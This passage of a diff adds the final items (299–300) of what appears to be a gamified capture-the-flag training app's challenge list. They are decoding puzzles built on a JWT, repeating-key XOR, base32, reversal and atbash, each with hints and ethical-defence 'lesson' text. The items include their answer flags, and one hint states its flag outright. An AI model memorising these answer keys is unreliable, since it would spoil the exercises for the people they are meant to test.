+      "hint": "Chain: b64dec <blob> -> hex2txt <out> -> rot13 <out> -> rev <out>",
+      "toolHint": "autodecode",
+      "lesson": "Practicing multi-layer offline decoding equips analysts to dissect real threat intelligence payloads safely."
+    },
+    {
+      "num": 299,
+      "id": "CTF-299",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Crypto",
+      "domain": "Ethical Crypto Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Sovereign Shield #13: JWT + Repeating-Key XOR National Seal",
+      "prompt": "[ELITE CRYPTO] Decode this signed sovereign CERT JWT via \"jwtdec\" then decrypt \"cipher_hex\" with \"xor SHIELD <hex>\": \"eyJhbGciOiJFZERTQSIsIm9yZyI6IkNFUlQtREVGRU5TRSJ9.eyJvcCI6IkNURi0yOTkiLCJjaXBoZXJfaGV4IjoiMTUgMWIgMzIgMDIgMTkgMDUgMDEgMGMgMTYgMTEgMDQgMDEgMGMgMDYgMDggMTEgMDUgMGIgMWQgMTcgN2IgN2MgNzUgMzkifQ.verified\"!",
+      "answers": [
+        "fs{guard_the_nation_299}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: jwtdec <jwt> -> xor SHIELD <cipher_hex>",
+      "toolHint": "jwtdec",
+      "lesson": "Combining structured token analysis with stream decryption validates end-to-end white-hat readiness."
+    },
+    {
+      "num": 300,
+      "id": "CTF-300",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Crypto",
+      "domain": "Grandmaster Finale // Ethical Defender",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "SOVEREIGN WHITE-HAT CAPSTONE (300/300): Defender of People & Nation",
+      "prompt": "[🏆 FINAL BOSS 300/300] You have trained strictly in ethical defense across all 9 CTF Categories, Anti-Scam Protection, National Portal Hardening, Ransomware Containment & Lawful DFIR! Unwrap the 4-layer Sovereign Defender Seal: \"GM2SANZVEA3DEIBXMMQDCNZAGBRSAMBUEAYTQIBQGUQDCMZAGA3SAMJZEAYWMIBRMEQDCNJAGE2SAMLCEAYTGIBRGUQDCZBAGFRCAMBREAZDSIBQG4QDCZA=\" (b32dec -> xor HERO -> rev -> atbash) to claim RANK 9 CISO GRANDMASTER & FULL UNRESTRICTED WORLD ACCESS!",
+      "answers": [
+        "fs{whitehat_defender_300}",
+        "whitehat_defender_300"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: b32dec <seal> -> xor HERO <out> -> rev <out> -> atbash <out> -> flag FS{WHITEHAT_DEFENDER_300}",
+      "toolHint": "b32dec",
+      "lesson": "CONGRATULATIONS, CISO GRANDMASTER WHITE-HAT! You conquered ALL 300/300 Ethical Cybersecurity Professional Missions (82,800 XP) — committed to protecting citizens, businesses, and national infrastructure against cybercriminals, scammers & ransomware!"
     }
   ]
 };
